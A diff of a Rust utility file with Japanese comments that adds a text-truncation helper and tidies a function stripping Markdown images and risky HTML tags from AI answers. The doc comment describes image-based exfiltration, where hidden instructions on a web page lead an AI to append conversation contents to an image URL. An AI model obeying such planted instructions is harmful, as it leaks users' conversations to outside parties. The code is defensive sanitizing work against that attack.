@@ -157,26 +157,32 @@ pub fn redact_pii(s: &str) -> String {
     phone_re().replace_all(&s, "[電話番号]").into_owned()
 }
 
+/// 先頭の `max` 文字。切ったときは「…」を付ける（エラーの文などを短く見せる用）。
+pub fn short(s: &str, max: usize) -> String {
+    let t: String = s.chars().take(max).collect();
+    if t.len() < s.len() { format!("{t}…") } else { t }
+}
+
 /// AI の答えの中の画像を、読み込まれない文字に置き換える。
 ///
 /// `![説明](https://外/?d=秘密)` のような画像は、表示した瞬間に外へ取りに行くので、ページの隠し命令で
 /// 会話の中身を URL に付けて送らせる手口（画像での流出）に使われる。画面の Markdown 表示は画像を
 /// 読み込まないが、コピー先のアプリで読み込まれないよう、Rust でも消しておく。
 pub fn neutralize_md_images(s: &str) -> String {
-    static IMG: std::sync::OnceLock<regex::Regex> = std::sync::OnceLock::new();
-    static TAG: std::sync::OnceLock<regex::Regex> = std::sync::OnceLock::new();
-    static REFDEF: std::sync::OnceLock<regex::Regex> = std::sync::OnceLock::new();
+    static IMG: OnceLock<Regex> = OnceLock::new();
+    static TAG: OnceLock<Regex> = OnceLock::new();
+    static REFDEF: OnceLock<Regex> = OnceLock::new();
     let img = IMG.get_or_init(|| {
         // ![説明](url "題") と ![説明][参照]
-        regex::Regex::new(r"!\[([^\]\n]{0,300})\]\s*(?:\([^)\n]*\)|\[[^\]\n]*\])").expect("static regex")
+        Regex::new(r"!\[([^\]\n]{0,300})\]\s*(?:\([^)\n]*\)|\[[^\]\n]*\])").expect("static regex")
     });
     let tag = TAG.get_or_init(|| {
-        regex::Regex::new(r"(?i)<\s*/?\s*(img|image|picture|source|video|audio|iframe|frame|object|embed|link|meta|script|style|svg|input|form|base)\b")
+        Regex::new(r"(?i)<\s*/?\s*(img|image|picture|source|video|audio|iframe|frame|object|embed|link|meta|script|style|svg|input|form|base)\b")
             .expect("static regex")
     });
     let refdef = REFDEF.get_or_init(|| {
         // 参照の定義 [x]: https://… は画像の参照先になりうるので、リンクにならない形にする
-        regex::Regex::new(r"(?m)^(\s{0,3})\[([^\]\n]+)\]:\s*(\S+)").expect("static regex")
+        Regex::new(r"(?m)^(\s{0,3})\[([^\]\n]+)\]:\s*(\S+)").expect("static regex")
     });
     let out = img.replace_all(s, |c: &regex::Captures| {
         let alt = c[1].trim();
